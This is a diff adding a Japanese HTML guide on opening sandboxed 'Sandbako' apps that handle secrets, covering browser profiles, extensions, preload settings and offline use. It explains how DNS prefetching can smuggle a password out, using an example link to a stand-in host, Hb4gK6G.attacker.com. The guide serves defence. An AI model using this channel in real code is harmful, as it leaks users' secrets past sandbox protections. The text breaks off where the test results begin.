@@ -1,0 +1,737 @@
+<!DOCTYPE html>
+<!-- AI-generated code -->
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Sandbako で秘密の値を扱うときの開き方</title>
+<style>
+    :root {
+        color-scheme: light dark;
+        --text: light-dark(#1a1a1a, #ececec);
+        --background: light-dark(#ffffff, #16181c);
+        --muted: light-dark(#555555, #b4b4b4);
+        --line: light-dark(#c8c8c8, #4a4d55);
+        --box: light-dark(#eef2fb, #232836);
+        --box-line: light-dark(#7d8fbf, #7d8fbf);
+        --note: light-dark(#fff6c8, #4a4220);
+        --note-line: light-dark(#c9b24a, #a8923a);
+        --code-background: light-dark(#f3f4f6, #23262d);
+        --link: light-dark(#0b57d0, #8ab4f8);
+        --hover-background: light-dark(#ffe98a, #6b5a00);
+        --pinned-background: light-dark(#bfe9c4, #1f5a2c);
+        --underline: light-dark(#2e8b3e, #6fcf7f);
+    }
+    body {
+        margin: 0;
+        color: var(--text);
+        background: var(--background);
+        font-family: Arial, "BIZ UDGothic", sans-serif;
+        font-size: 16px;
+        line-height: 1.75;
+    }
+    .page {
+        box-sizing: border-box;
+        max-width: 860px;
+        margin: 0 auto;
+        padding: 16px;
+    }
+    .page a {
+        color: var(--link);
+    }
+    /* 長い URL などの、区切りの無い文字列を折り返す（コードは折り返さない）
+       Wraps long strings without break points, such as URLs (code is not wrapped) */
+    .page p, .page li, .page td {
+        overflow-wrap: anywhere;
+    }
+    .page h1 {
+        font-size: 1.6em;
+        line-height: 1.35;
+    }
+    .page h2 {
+        margin-top: 2em;
+        padding-bottom: 0.2em;
+        border-bottom: 1px solid var(--line);
+        font-size: 1.35em;
+    }
+    .page h3 {
+        margin-top: 1.8em;
+        font-size: 1.15em;
+    }
+    .page h4 {
+        margin-top: 1.5em;
+        font-size: 1.02em;
+    }
+    .page code, .page pre {
+        font-family: Iosevka, "BIZ UDGothic", monospace;
+    }
+    .page code {
+        padding: 0 0.25em;
+        border-radius: 4px;
+        background: var(--code-background);
+    }
+    .page pre {
+        margin: 0.6em 0;
+        padding: 0.7em 0.9em;
+        overflow-x: auto;
+        border-radius: 6px;
+        background: var(--code-background);
+        line-height: 1.5;
+    }
+    .page pre code {
+        padding: 0;
+        background: none;
+    }
+    .toc {
+        margin: 1.2em 0;
+        padding: 0.6em 1em;
+        border: 1px solid var(--line);
+        border-radius: 6px;
+    }
+    .toc-title {
+        margin: 0;
+        font-weight: bold;
+    }
+    .toc ul {
+        margin: 0.3em 0;
+        padding-left: 1.3em;
+    }
+    .figure {
+        margin: 1.2em 0;
+    }
+    .figure-body {
+        overflow-x: auto;
+    }
+    .figure-body svg {
+        display: block;
+        max-width: 100%;
+        min-width: 330px;
+        height: auto;
+        margin: 0 auto;
+    }
+    .caption {
+        margin: 0.4em 0 0;
+        text-align: center;
+        color: var(--muted);
+        font-size: 0.92em;
+    }
+    .table-body {
+        overflow-x: auto;
+    }
+    .table-body table {
+        margin: 0 auto;
+        border-collapse: collapse;
+    }
+    .table-body th, .table-body td {
+        padding: 0.35em 0.6em;
+        border: 1px solid var(--line);
+        vertical-align: top;
+    }
+    .table-body th {
+        background: var(--box);
+        text-align: left;
+    }
+
+    /* 図の中の形と文字 / Shapes and text in the figure */
+    .svg-text {
+        fill: var(--text);
+        font-family: Arial, "BIZ UDGothic", sans-serif;
+        font-size: 14px;
+    }
+    .svg-mono {
+        font-family: Iosevka, "BIZ UDGothic", monospace;
+    }
+    .svg-box {
+        fill: var(--box);
+        stroke: var(--box-line);
+    }
+    .svg-note {
+        fill: var(--note);
+        stroke: var(--note-line);
+    }
+    .svg-lifeline {
+        stroke: var(--box-line);
+        stroke-width: 1.5;
+    }
+    .svg-arrow {
+        stroke: var(--text);
+        stroke-width: 1.5;
+        fill: none;
+    }
+    .svg-arrow-dashed {
+        stroke-dasharray: 5 4;
+    }
+    .svg-arrow-head {
+        fill: var(--text);
+    }
+
+    /* 内容をどこで確認したかの区分のタグ。目立たないように、小さく薄い色にする（意味は末尾の章で説明する）
+       Tags showing where the content was confirmed. Small and faint so they do not stand out (explained in the last chapter) */
+    a.tag { text-decoration: underline; }
+    .tag {
+        margin-left: 0.25em;
+        padding: 0 0.3em;
+        border: 1px solid var(--line);
+        border-radius: 3px;
+        color: var(--muted);
+        font-size: 0.72em;
+        white-space: nowrap;
+        vertical-align: 0.1em;
+    }
+
+    /* 本文と図・コードの対応する文字列 / Matching strings between the text and the figure or code */
+    .ref {
+        border-radius: 3px;
+        cursor: pointer;
+    }
+    .refs-underlined .ref {
+        text-decoration: underline dashed var(--underline);
+        text-decoration-thickness: 2px;
+        text-underline-offset: 3px;
+    }
+    .ref.hovered, .ref-target.hovered {
+        background: var(--hover-background);
+    }
+    .ref.pinned, .ref-target.pinned {
+        background: var(--pinned-background);
+    }
+    .ref-target {
+        border-radius: 3px;
+    }
+    .ref-svg-background {
+        fill: transparent;
+    }
+    .ref-svg-background.hovered {
+        fill: var(--hover-background);
+    }
+    .ref-svg-background.pinned {
+        fill: var(--pinned-background);
+    }
+</style>
+</head>
+<body>
+<div class="page">
+
+<h1>Sandbako で秘密の値を扱うときの開き方</h1>
+
+<p>Sandbako を使ったアプリで、パスワードのような秘密の値を扱うときの開き方のガイドです。Sandbako だけでは止められないものがあるので、指定のブラウザーで、拡張機能とプリロードの設定を変えたプロファイルで開きます。iPhone では、さらにネットワークを切って使います。理由と対策の全体は、<a href="#overview">Sandbako が止めるものと、止められないもの</a>にまとめています。</p>
+
+<nav class="toc" aria-label="目次">
+    <p class="toc-title">目次</p>
+    <ul>
+        <li><a href="#overview">Sandbako が止めるものと、止められないもの</a></li>
+        <li><a href="#profile">プロファイルを用意する</a>
+            <ul>
+                <li><a href="#everyday">普段のプロファイルの設定を変える（お勧め）</a>
+                    <ul>
+                        <li><a href="#everyday-chrome">Chrome（Windows、Mac、Linux）</a></li>
+                        <li><a href="#everyday-safari-iphone">Safari（iPhone）</a></li>
+                    </ul>
+                </li>
+                <li><a href="#dedicated">専用のプロファイルを作る</a>
+                    <ul>
+                        <li><a href="#profile-chrome">Chrome（Windows、Mac、Linux）</a></li>
+                        <li><a href="#profile-safari-iphone">Safari（iPhone）</a></li>
+                    </ul>
+                </li>
+            </ul>
+        </li>
+        <li><a href="#offline">iPhone では、さらにネットワークを切って使う</a></li>
+        <li><a href="#other">その他の注意</a></li>
+        <li><a href="#dns-prefetch">DNS プリフェッチの仕組みと試した結果</a>
+            <ul>
+                <li><a href="#mechanism">仕組み</a></li>
+                <li><a href="#results">試した結果</a>
+                    <ul>
+                        <li><a href="#results-prefetch">DNS プリフェッチが起きるか</a></li>
+                        <li><a href="#results-offline">ネットワークを切ったとき</a></li>
+                    </ul>
+                </li>
+            </ul>
+        </li>
+        <li><a href="#check">自分の環境を確かめる</a>
+            <ul>
+                <li><a href="#check-page">試験のページを置く</a></li>
+                <li><a href="#check-tcpdump">macOS と Linux で確かめる（tcpdump）</a></li>
+                <li><a href="#check-net-export">Windows で確かめる（Chrome の net-export）</a></li>
+            </ul>
+        </li>
+        <li><a href="#tags">確認の区分について</a></li>
+    </ul>
+</nav>
+
+<h2 id="overview">Sandbako が止めるものと、止められないもの</h2>
+
+<p>Sandbako は、アプリが扱う値（入力した値や作った値）が外へ出ないように、CSP と sandbox の iframe で、ブラウザーに次のものを止めさせます。</p>
+
+<ul>
+    <li>外への通信と、外部のファイルの読み込み</li>
+    <li>ほかのページへの移動と、新しいウィンドウ</li>
+    <li>ブラウザーへの保存（localStorage、IndexedDB、Cookie など）</li>
+    <li>ダウンロード</li>
+    <li>WebRTC（ブラウザーどうしの直接の通信）</li>
+    <li>ブラウザーの翻訳とスペル チェック（ページの文字を外のサーバーに送ることがあるため）</li>
+</ul>
+
+<p>ただし、次の 3つは、Sandbako では止められません。パスワードのような秘密の値を扱うアプリでは、これに気を付けて開いてください。</p>
+
+<ul>
+    <li><strong>拡張機能：</strong>ページの中身（入力した値や表示された値）を読み取れる拡張機能があり、読み取った値を外へ送る通信は、CSP では止まりません。</li>
+    <li><strong>DNS プリフェッチ：</strong>アプリのコードが入力値を入れたホスト名をブラウザーに DNS プリフェッチ（DNS の先読み）させると、そのホスト名が DNS サーバーに届きます（<a href="#dns-prefetch">DNS プリフェッチの仕組みと試した結果</a>）。アプリのコードにそういう処理が無ければ起きません。</li>
+    <li><strong>コピー：</strong>使う人が「コピー」などを押すと、値がクリップボードに書かれます。クリップボードの値は、ほかのアプリからも読めます。</li>
+</ul>
+
+<p>対策は、次の 4つです。</p>
+
+<ul>
+    <li><strong>指定のブラウザーで開く：</strong>Windows、Mac、Linux では Chrome、iPhone では Safari で開きます。アプリ内ブラウザー（Working Copy のプレビューなど）では開きません。表示しているアプリ自身が、ページの中身を読めるからです。ほかのブラウザー（Mac の Safari、Firefox、Edge など）は、この資料の対象外です。</li>
+    <li><strong><a href="#profile">設定を変えたプロファイルで開く</a>：</strong>拡張機能がページを読めないようにします。Chrome では、DNS プリフェッチも止めます。普段のプロファイルの設定を変える方法と、専用のプロファイルを作る方法があります。</li>
+    <li><strong><a href="#offline">iPhone では、さらにネットワークを切って使う</a>：</strong>iPhone の Safari は、プロファイルで DNS プリフェッチを防げないからです。アプリのコードと、説明の画面の「このファイルに取り込んだもの」のライブラリを、すべて信頼できる（自分で書いた、または中身を確かめた）なら、この手順は要りません。</li>
+    <li><strong>コピーした値は、貼り付けたら消す：</strong>別の文字を上書きコピーして、クリップボードから消します。iPhone では、ほかのアプリがクリップボードの値をペーストすると通知が出るので、身に覚えのない通知に気を付けます。Windows で「クリップボードの履歴」をオンにしていると、別の文字を上書きコピーしても、前にコピーした値が履歴に残ります（最大 25 項目。PC を再起動すると消えます）<a class="tag" href="https://support.microsoft.com/ja-JP/Windows/Apps/using-the-clipboard">ドキュメント</a>。そのときは、Windows ロゴ キー + V で履歴を開き、「すべてクリア」を選ぶか、その値の「詳細 (...)」から「削除」を選びます<a class="tag" href="https://support.microsoft.com/ja-JP/Windows/Apps/using-the-clipboard">ドキュメント</a>。履歴をデバイスの間で同期する設定にしていると、値は Microsoft のクラウドにも送られます。秘密の値を扱う PC では、同期をオフにしておくことを勧めます<a class="tag" href="https://support.microsoft.com/ja-JP/Windows/Apps/using-the-clipboard">ドキュメント</a>。</li>
+</ul>
+
+<h2 id="profile">プロファイルを用意する</h2>
+
+<p>拡張機能がページを読めないようにし、Chrome では DNS プリフェッチを止めるプロファイルを用意します。このように設定したプロファイルを、この資料と Sandbako の説明の画面では「制限環境」と呼びます。Sandbako のページの右上の「制限環境推奨」は、制限環境で開くことを勧める表示です。iPhone では、その前に ✈️（機内モード）、🛜（Wi-Fi オフ）、👤（プロファイル）の印が付きます。方法は 2つあります。Chrome の画面では、プロファイルは「プロフィール」と表示されます。</p>
+
+<ul>
+    <li><strong><a href="#everyday">普段のプロファイルの設定を変える（お勧め）</a>：</strong>プロファイルを切り替える必要がないので、切り替え忘れのミスが起きません。代わりに、拡張機能を入れたり更新したりしたときに、その拡張機能の設定を確かめる必要があります。</li>
+    <li><strong><a href="#dedicated">専用のプロファイルを作る</a>：</strong>拡張機能が 1つも無いプロファイルなので、拡張機能ごとの確認が要りません。代わりに、開くたびにプロファイルを切り替える必要があります。</li>
+</ul>
+
+<h3 id="everyday">普段のプロファイルの設定を変える（お勧め）</h3>
+
+<p>普段使う拡張機能は残したまま、拡張機能ごとに、Sandbako のファイルを読めないように設定します。</p>
+
+<h4 id="everyday-chrome">Chrome（Windows、Mac、Linux）</h4>
+
+<ol>
+    <li>設定 &gt; パフォーマンス を開き、「ページをプリロードする」をオフにする。この設定はプロファイルごとです<span class="tag">試した</span>。普段のブラウジングで、ページの表示が少し遅くなることがあります<span class="tag">推測</span>。</li>
+    <li>chrome://extensions を開き、拡張機能ごとに「詳細」を押して、次の 2つを設定する。
+        <ul>
+            <li>「ファイルの URL へのアクセスを許可する」をオフにする（ファイルを手元で開くとき）。拡張機能は、この設定がオンのときだけ、手元のファイル（file:// のページ）を読めます。この設定は、使う人が自分でオンにするまでオフです<a class="tag" href="https://developer.chrome.com/docs/extensions/develop/concepts/match-patterns">ドキュメント</a>。</li>
+            <li>「サイトへのアクセス」を「クリックされた場合のみ」にする（https のページとして開くとき）。「クリックされた場合のみ」にした拡張機能は、そのページで拡張機能のアイコンを押したときだけ、ページを読めます<a class="tag" href="https://support.google.com/chrome_webstore/answer/2664769?hl=ja">ドキュメント</a>。Sandbako のページでは、拡張機能のアイコンを押さないでください。</li>
+        </ul>
+        <ul><li>拡張機能を新しく入れたときと、更新で権限が変わったときは、その拡張機能でこの手順をやり直します。オフにできない拡張機能は、会社などの管理者がポリシーで入れたものです。その Chrome では、拡張機能を止められないので、専用のプロファイルの方法も使えません。</li></ul>
+    </li>
+    <li>設定 &gt; Google のサービス の「Chrome の機能と動作の改善に協力する」をオフにする（理由は<a href="#profile-chrome">専用のプロファイルの手順 5</a> と同じ）。</li>
+    <li><a href="#check">自分の環境を確かめる</a>の手順で、このプロファイルで DNS プリフェッチが起きないことを確かめる。</li>
+</ol>
+
+<h4 id="everyday-safari-iphone">Safari（iPhone）</h4>
+
+<p>iPhone の Safari の拡張機能は、Web サイトごとに、読んでよいかの許可を持ちます。許可は「確認」「許可」「拒否」のどれかに変えられ、許可するときは「1日だけ」「このサイトで常に」「すべてのサイトで常に」から選びます<a class="tag" href="https://developer.apple.com/documentation/safariservices/managing-safari-web-extension-permissions">ドキュメント</a>。この 2組の表示の名前は、英語の資料（Ask、Allow、Deny など）から考えたものです<span class="tag">推測</span>。Safari でページを開いているときは、「機能拡張を管理」から、そのサイトでの機能拡張のオンとオフを切り替えられます<a class="tag" href="https://support.apple.com/ja-jp/guide/iphone/iphab0432bf6/ios">ドキュメント</a>。</p>
+
+<ol>
+    <li>設定 &gt; アプリ &gt; Safari &gt; 機能拡張 を開き、拡張機能ごとに、Sandbako のページを置いたサイトが「許可」になっていないこと、「すべての Web サイトで常に許可」になっていないことを確かめる。なっていれば、「確認」か「拒否」にする。</li>
+    <li>Sandbako のページで、拡張機能の許可を求められても許可しない。</li>
+    <li>設定 &gt; プライバシーとセキュリティ &gt; 解析および改善 で、「iPhone 解析を共有」をオフにする（理由は<a href="#profile-safari-iphone">専用のプロファイルの手順 3</a> と同じ）。</li>
+</ol>
+
+<p>DNS プリフェッチは止まらないので、信頼できないアプリでは、<a href="#offline">iPhone では、さらにネットワークを切って使う</a>の手順と組み合わせます。</p>
+
+<h3 id="dedicated">専用のプロファイルを作る</h3>
+
+<p>秘密の値を扱うファイルを開くためだけのプロファイルを、普段のプロファイルと分けて作ります。プロファイルごとに拡張機能と設定が分かれるので、普段使う拡張機能や設定を変えずに済みます。</p>
+
+<figure class="figure">
+<div class="table-body">
+<table>
+    <tr><th>ブラウザー</th><th>拡張機能</th><th>DNS プリフェッチ</th></tr>
+    <tr><td>Chrome（Windows、Mac、Linux）</td><td>止まる</td><td>止まる（Windows と Mac で試した。Linux は<span class="tag">推測</span>）</td></tr>
+    <tr><td>Safari（iPhone）</td><td>止まる</td><td>止まらない（<a href="#offline">iPhone では、さらにネットワークを切って使う</a>）</td></tr>
+</table>
+</div>
+<figcaption class="caption">表: 専用のプロファイルで止まるもの</figcaption>
+</figure>
+
+<h4 id="profile-chrome">Chrome（Windows、Mac、Linux）</h4>
+
+<p>拡張機能と DNS プリフェッチの両方を止めるプロファイルを作ります。アカウントなしで作り、拡張機能を入れず、「ページをプリロードする」をオフにします。Chrome は拡張機能と設定をプロファイルごとに持つので、普段のプロファイルには影響しません<span class="tag">推測</span>。Windows、Mac、Linux で同じ手順です。Linux では、プリロードをオフにすると DNS プリフェッチが止まることを試していないので、手順 6 で確かめてください。ゲスト モードは、開くたびに設定が初期状態（プリロードがオン）に戻ると考えているので<span class="tag">推測</span>、代わりに使えません。</p>
+
+<ol>
+    <li>Chrome の右上のプロフィールのアイコンを押し、「Chrome プロフィールを追加」を押す。</li>
+    <li>「アカウントなしで続行」を選び、名前（例: Sandbako 用）を付けて「完了」を押す。新しいウィンドウが開く。
+        <ul><li>アカウントでログインして同期すると、ほかのパソコンの拡張機能が入ってきます。そこで削除すると、同期しているほかのパソコンからも消えることがあります<span class="tag">推測</span>。そのため、アカウントなしで作ります。</li></ul>
+    </li>
+    <li>新しいウィンドウで、設定 &gt; パフォーマンス を開き、「ページをプリロードする」をオフにする。</li>
+    <li>同じウィンドウで chrome://extensions を開き、拡張機能が 1つも無いことを確かめる。入っていたら削除する。このプロファイルでは、拡張機能を入れない。
+        <ul><li>削除できない拡張機能は、会社などの管理者がポリシーで入れたものです。その Chrome では、拡張機能を止められません。</li></ul>
+    </li>
+    <li>同じウィンドウで、設定 &gt; Google のサービス の「Chrome の機能と動作の改善に協力する」をオフにする。見つからないときは、設定の上の検索欄に「改善」と入れる。
+        <ul><li>ブラウザーが落ちたときに送られる報告には、メモリーの中身の一部が入ることがあり、その中に入力した値が混ざる可能性があるためです<span class="tag">推測</span>。この設定は、プロファイルごとではなく Chrome 全体に効きます<span class="tag">試した</span>。変えると Chrome の再起動を求められ、再起動すると、ほかのプロファイルの設定も同じになります。そのため、普段のプロファイルでも送られなくなります。</li></ul>
+    </li>
+    <li><a href="#check">自分の環境を確かめる</a>の手順で、このプロファイルで DNS プリフェッチが起きないことを確かめる。</li>
+</ol>
+
+<p>秘密の値を扱うファイルは、プロフィールのアイコンからこのプロファイルに切り替えたウィンドウで開きます。</p>
+
+<h4 id="profile-safari-iphone">Safari（iPhone）</h4>
+
+<p>拡張機能を止めるプロファイルを作ります。iPhone（iOS 18.7）で、この手順でプロファイルを作って使えることを試しました。プロファイルの機能は iOS 17 以降で使えます<a class="tag" href="https://support.apple.com/ja-jp/guide/iphone/iphd27a9ff22/ios">ドキュメント</a>。</p>
+
+<ol>
+    <li>設定 &gt; アプリ &gt; Safari を開き、「新規プロファイル」を押して、名前（例: Sandbako 用）を付けて作る。</li>
+    <li>作ったプロファイルの「機能拡張」で、すべての拡張機能をオフにする。</li>
+    <li>設定 &gt; プライバシーとセキュリティ &gt; 解析および改善 で、「iPhone 解析を共有」をオフにする。
+        <ul><li>Safari が落ちたときの報告に、入力した値が混ざる可能性があるためです<span class="tag">推測</span>。この設定は Safari のプロファイルではなく、iPhone 全体の設定です。</li></ul>
+    </li>
+    <li>Safari で、タブの一覧のボタンからプロファイルを切り替えて使う。</li>
+</ol>
+
+<p>作ったプロファイルは、同じ Apple アカウントの Mac や iPad の Safari にも表示されます。DNS プリフェッチは止まらないので、信頼できないアプリでは、次の章の手順と組み合わせます。</p>
+
+<h2 id="offline">iPhone では、さらにネットワークを切って使う</h2>
+
+<p>iPhone の Safari は、どちらのプロファイルの方法でも DNS プリフェッチを防げません。そのため、信頼できないアプリを使うときは、ネットワークを切ります（根拠は<a href="#results-offline">ネットワークを切ったときの試した結果</a>）。</p>
+
+<p>DNS プリフェッチは、アプリが link の要素を足した瞬間に問い合わせを出します。ネットワークを切っている間に足されても、問い合わせは失敗するだけで、後で出し直されません。ただし、ページを開いたままネットワークをつなぎ直すと、アプリはつながったこと（online イベント）を知り、その後に値を入れた link を足せます。そのため、ネットワークをつなぐ前に、タブを閉じてアプリのスクリプトを止めます。sandbox の中では保存もできないので、閉じた後に値を送る手段は残りません。</p>
+
+<ol>
+    <li>設定を変えたプロファイル（普段のプロファイルか、専用のプロファイル）で、ページを開く。https のページは読み込みにネットワークが要るので、この時点ではつないでおく。</li>
+    <li>機内モードにする。Wi-Fi が切れたことも確かめる（機内モードのまま Wi-Fi をオンにできるため）。</li>
+    <li>秘密の値を作る、または入力する。必要ならコピーする。</li>
+    <li>タブを閉じる。戻るボタンで別のページへ移るだけだと、ページがバックフォワード キャッシュ（bfcache）に残り、戻ったときに動き出すことがあるので、閉じる。</li>
+    <li>機内モードを解除する。</li>
+</ol>
+
+<p>ページは、自分の https のサーバーか GitHub Pages に置いたものを、手順 1 で開きます。ネットワークを切ったまま開けるように HTML をダウンロードしておいても、iPhone の Safari では開けないからです。ファイル アプリで開くと、プレビュー（クイック ルック）になり、スクリプトが動きません。Working Copy のようなアプリ内ブラウザーでは開けますが、表示しているアプリ自身がページの中身を読めるので、危険です。</p>
+
+<h2 id="other">その他の注意</h2>
+
+<p>入力した値や作った値が、ブラウザーや iPhone の仕組みを通って残ったり送られたりすることがあります。</p>
+
+<ul>
+    <li><strong>パスワードの保存：</strong>入力欄が type="password" だと、Chrome や iPhone が、パスワードを保存するかを聞いてきます。保存すると、パスワード マネージャーに残ります。アカウントで同期していれば、クラウドにも送られます。保存は断ります。</li>
+    <li><strong>iPhone のキーボード：</strong>他社製のキーボード アプリ（フル アクセスを許可したもの）は、入力した値を読める可能性があります<span class="tag">推測</span>。秘密の値は、標準のキーボードで入力します。</li>
+</ul>
+
+<h2 id="dns-prefetch">DNS プリフェッチの仕組みと試した結果</h2>
+
+<h3 id="mechanism">仕組み</h3>
+
+<p>次の図は、アプリが入力値（例: パスワードの Hb4gK6G）を入れたホスト名の問い合わせが、攻撃者の権威 DNS サーバーまで届く道筋を表します。</p>
+
+<figure class="figure">
+<div class="figure-body">
+<svg viewBox="0 0 1000 620" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="問い合わせが攻撃者の権威 DNS サーバーまで届く道筋の図">
+    <defs>
+        <marker id="arrow-head" viewBox="0 0 10 10" refX="10" refY="5" markerWidth="9" markerHeight="9" orient="auto-start-reverse">
+            <path class="svg-arrow-head" d="M 0 0 L 10 5 L 0 10 z"/>
+        </marker>
+    </defs>
+
+    <!-- 縦の線（それぞれの役者） / Lifelines -->
+    <line class="svg-lifeline" x1="75"  y1="58" x2="75"  y2="610"/>
+    <line class="svg-lifeline" x1="215" y1="58" x2="215" y2="610"/>
+    <line class="svg-lifeline" x1="355" y1="58" x2="355" y2="610"/>
+    <line class="svg-lifeline" x1="500" y1="58" x2="500" y2="610"/>
+    <line class="svg-lifeline" x1="645" y1="58" x2="645" y2="610"/>
+    <line class="svg-lifeline" x1="785" y1="58" x2="785" y2="610"/>
+    <line class="svg-lifeline" x1="925" y1="58" x2="925" y2="610"/>
+
+    <!-- 役者の箱 / Participant boxes -->
+    <rect class="svg-box" x="10"  y="8" width="130" height="50" rx="6"/>
+    <rect class="svg-box" x="150" y="8" width="130" height="50" rx="6"/>
+    <rect class="svg-box" x="290" y="8" width="130" height="50" rx="6"/>
+    <rect class="svg-box" x="425" y="8" width="150" height="50" rx="6"/>
+    <rect class="svg-box" x="580" y="8" width="130" height="50" rx="6"/>
+    <rect class="svg-box" x="720" y="8" width="130" height="50" rx="6"/>
+    <rect class="svg-box" x="860" y="8" width="130" height="50" rx="6"/>
+    <text class="svg-text" text-anchor="middle" x="75" y="29">アプリ</text>
+    <text class="svg-text" text-anchor="middle" x="75" y="48">（sandbox の中）</text>
+    <text class="svg-text" text-anchor="middle" x="215" y="38">ブラウザー</text>
+    <text class="svg-text" text-anchor="middle" x="355" y="38">家のルーター</text>
+    <text class="svg-text" text-anchor="middle" x="500" y="29"><tspan class="ref-target" data-ref="provider">プロバイダーの</tspan></text>
+    <text class="svg-text" text-anchor="middle" x="500" y="48"><tspan class="ref-target" data-ref="provider">DNS サーバー</tspan></text>
+    <text class="svg-text" text-anchor="middle" x="645" y="38"><tspan class="ref-target" data-ref="root">ルート サーバー</tspan></text>
+    <text class="svg-text" text-anchor="middle" x="785" y="29"><tspan class="ref-target" data-ref="com">com の</tspan></text>
+    <text class="svg-text" text-anchor="middle" x="785" y="48"><tspan class="ref-target" data-ref="com">TLD サーバー</tspan></text>
+    <text class="svg-text" text-anchor="middle" x="925" y="29"><tspan class="ref-target" data-ref="attacker">攻撃者の権威</tspan></text>
+    <text class="svg-text" text-anchor="middle" x="925" y="48"><tspan class="ref-target" data-ref="attacker">DNS サーバー</tspan></text>
+
+    <!-- 1. アプリ → ブラウザー / App to browser -->
+    <text class="svg-text" text-anchor="start" x="12" y="84"><tspan class="ref-target svg-mono" data-ref="link">link rel="dns-prefetch"</tspan> を足す</text>
+    <text class="svg-text svg-mono" text-anchor="start" x="12" y="103">href="https://<tspan class="ref-target" data-ref="name">Hb4gK6G.attacker.com</tspan>"</text>
+    <line class="svg-arrow" x1="75" y1="114" x2="215" y2="114" marker-end="url(#arrow-head)"/>
+
+    <!-- ブラウザーの注 / Note over the browser -->
+    <rect class="svg-note" x="125" y="128" width="180" height="50" rx="4"/>
+    <text class="svg-text" text-anchor="middle" x="215" y="149">CSP も sandbox も</text>
+    <text class="svg-text" text-anchor="middle" x="215" y="168">この問い合わせを止めない</text>
+
+    <!-- 2. ブラウザー → ルーター / Browser to router -->
+    <text class="svg-text" text-anchor="middle" x="285" y="205"><tspan class="ref-target" data-ref="name">Hb4gK6G.attacker.com</tspan> の</text>
+    <text class="svg-text" text-anchor="middle" x="285" y="224">IP アドレスは？</text>
+    <line class="svg-arrow" x1="215" y1="235" x2="355" y2="235" marker-end="url(#arrow-head)"/>
+
+    <!-- 3. ルーター → プロバイダー / Router to provider -->
+    <text class="svg-text" text-anchor="middle" x="427" y="264">同じ問い合わせを転送</text>
+    <line class="svg-arrow" x1="355" y1="275" x2="500" y2="275" marker-end="url(#arrow-head)"/>
+
+    <!-- 4・5. プロバイダー ⇄ ルート / Provider and root -->
+    <text class="svg-text" text-anchor="middle" x="572" y="304">attacker.com の担当は？</text>
+    <line class="svg-arrow" x1="500" y1="315" x2="645" y2="315" marker-end="url(#arrow-head)"/>
+    <text class="svg-text" text-anchor="middle" x="572" y="342"><tspan class="ref-target" data-ref="com">com の TLD サーバー</tspan>に聞いて</text>
+    <line class="svg-arrow svg-arrow-dashed" x1="645" y1="353" x2="500" y2="353" marker-end="url(#arrow-head)"/>
+
+    <!-- 6・7. プロバイダー ⇄ .com / Provider and .com -->
+    <text class="svg-text" text-anchor="middle" x="642" y="382">attacker.com の担当は？</text>
+    <line class="svg-arrow" x1="500" y1="393" x2="785" y2="393" marker-end="url(#arrow-head)"/>
+    <text class="svg-text" text-anchor="middle" x="642" y="420"><tspan class="ref-target" data-ref="attacker">攻撃者の権威 DNS サーバー</tspan>に聞いて</text>
+    <line class="svg-arrow svg-arrow-dashed" x1="785" y1="431" x2="500" y2="431" marker-end="url(#arrow-head)"/>
+
+    <!-- 8. プロバイダー → 攻撃者 / Provider to attacker -->
+    <text class="svg-text" text-anchor="middle" x="712" y="460"><tspan class="ref-target" data-ref="name">Hb4gK6G.attacker.com</tspan> の</text>
+    <text class="svg-text" text-anchor="middle" x="712" y="479">IP アドレスは？</text>
+    <line class="svg-arrow" x1="500" y1="490" x2="925" y2="490" marker-end="url(#arrow-head)"/>
+
+    <!-- 攻撃者の注 / Note over the attacker -->
+    <rect class="svg-note" x="795" y="504" width="200" height="50" rx="4"/>
+    <text class="svg-text" text-anchor="middle" x="895" y="525">届いたホスト名を記録すれば</text>
+    <text class="svg-text" text-anchor="middle" x="895" y="544">Hb4gK6G が分かる</text>
+
+    <!-- 9. 攻撃者 → プロバイダー / Attacker to provider -->
+    <text class="svg-text" text-anchor="middle" x="712" y="584">見つからない（など）</text>
+    <line class="svg-arrow svg-arrow-dashed" x1="925" y1="595" x2="500" y2="595" marker-end="url(#arrow-head)"/>
+</svg>
+</div>
+<figcaption class="caption">図: 問い合わせが攻撃者の権威 DNS サーバーまで届く道筋</figcaption>
+</figure>
+
+<p>DNS プリフェッチは、ページの中にあるホスト名を、リンク先を開く前に DNS で問い合わせておく機能です。ページに <code>&lt;link rel="dns-prefetch" href="https://__HostName__"&gt;</code> の要素が入ると、ブラウザーは、その時点でホスト名を DNS サーバーに問い合わせます。HTML に書いた要素なら読み込んだとき、スクリプトで足した要素なら足したときです。リンクを押す必要はありません。CSP の default-src 'none' は、この問い合わせを止めません。sandbox の iframe の中でも止まりません。その結果、Sandbako が止めている通信とは別の道で、入力値が外へ漏れえます。</p>
+
+<ul>
+    <li><strong>漏れるタイミング：</strong>アプリが <span class="ref" data-ref="link">link rel="dns-prefetch"</span> の要素を足した瞬間です。悪意のあるアプリなら、パスワードを作った直後や入力を受け取った直後に、その値を入れた要素を足します。</li>
+    <li><strong>攻撃者の権威 DNS サーバーの場所：</strong>インターネットのどこにでも置けます。攻撃者は attacker.com のようなドメインを借り、そのドメインのホスト名の問い合わせに答えるサーバー（権威 DNS サーバー）として、自分のサーバーを登録します。<span class="ref" data-ref="com">com の TLD サーバー</span>はその登録に従って、<span class="ref" data-ref="provider">プロバイダーの DNS サーバー</span>（フル リゾルバー）に「<span class="ref" data-ref="attacker">攻撃者の権威 DNS サーバー</span>に聞いて」と答えます。</li>
+    <li><strong>届く理由：</strong>フル リゾルバーは、知らないホスト名を、担当のサーバーにたどって聞きに行きます。<span class="ref" data-ref="name">Hb4gK6G.attacker.com</span> のように毎回違うホスト名は、どこにもキャッシュされていないので、毎回、攻撃者の権威 DNS サーバーまで届きます。attacker.com の担当がキャッシュされていれば、<span class="ref" data-ref="root">ルート サーバー</span>と TLD サーバーへの問い合わせは省かれますが、権威 DNS サーバーへの問い合わせは省かれません。</li>
+    <li><strong>答えは要らない：</strong>攻撃者は、問い合わせを受け取った時点で値を知ります。「見つからない」と答えても、何も答えなくてもかまいません。そのため、ブラウザー側で答えが「見つからない」になっても、漏れは防げていません。</li>
+</ul>
+
+<p>道筋の図の attacker.com は、説明のための例です。</p>
+
+<h3 id="results">試した結果</h3>
+
+<h4 id="results-prefetch">DNS プリフェッチが起きるか</h4>
+
+<p>次の条件で試しました<span class="tag">試した</span>。</p>
+
+<ul>
